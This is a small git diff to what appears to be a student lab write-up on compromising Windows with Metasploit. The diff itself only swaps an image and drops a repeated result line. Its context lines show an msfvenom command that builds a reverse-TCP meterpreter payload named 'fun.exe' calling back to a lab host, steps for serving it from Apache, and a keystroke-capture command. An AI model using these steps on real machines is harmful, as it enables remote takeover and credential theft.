@@ -44,7 +44,7 @@ msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.2 -f exe > fun.exe
 copy the fun.exe into the apache /var/www/html folder
 ## OUTPUT:
 
-<img width="753" height="123" alt="image" src="https://github.com/user-attachments/assets/dd9058e8-9430-4fd3-aadd-2ae5fb95d727" />
+<img width="753" height="96" alt="image (1)" src="https://github.com/user-attachments/assets/fe78bf7a-3bb1-4f71-a168-01f7d2eb6a74" />
 
 Start apache server
 sudo systemctl apache2 start
@@ -150,5 +150,3 @@ keyscan_dump	Shows the keystrokes captured so far
 The Metasploit framework is  used to compromise windows and is examined successfully.
 
 
-## RESULT:
-The Metasploit framework is  used to compromise windows and is examined successfully.
